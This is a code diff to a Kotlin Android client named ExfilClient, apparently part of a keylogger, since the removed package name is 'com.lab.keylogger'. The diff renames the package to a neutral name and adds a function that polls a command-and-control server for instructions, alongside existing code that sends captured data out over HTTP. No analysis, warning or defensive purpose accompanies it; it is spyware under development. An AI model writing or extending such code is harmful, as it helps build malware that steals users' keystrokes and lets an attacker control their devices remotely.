@@ -1,8 +1,9 @@
-package com.lab.keylogger
+package com.ujicoba
 
 import okhttp3.*
 import okhttp3.MediaType.Companion.toMediaType
 import okhttp3.RequestBody.Companion.toRequestBody
+import org.json.JSONObject
 
 object ExfilClient {
     private val client = OkHttpClient()
@@ -23,6 +24,22 @@ object ExfilClient {
         client.newCall(req).enqueue(object : Callback {
             override fun onFailure(call: Call, e: java.io.IOException) {}
             override fun onResponse(call: Call, response: Response) { response.close() }
+        })
+    }
+
+    fun pollCommand(callback: (String?) -> Unit) {
+        val req = Request.Builder().url("$C2_BASE/cmd").get().build()
+        client.newCall(req).enqueue(object : Callback {
+            override fun onFailure(call: Call, e: java.io.IOException) { callback(null) }
+            override fun onResponse(call: Call, response: Response) {
+                response.use {
+                    val body = it.body?.string() ?: "{}"
+                    val cmd = try {
+                        JSONObject(body).optString("cmd").ifBlank { null }
+                    } catch (e: Exception) { null }
+                    callback(cmd)
+                }
+            }
         })
     }
 }
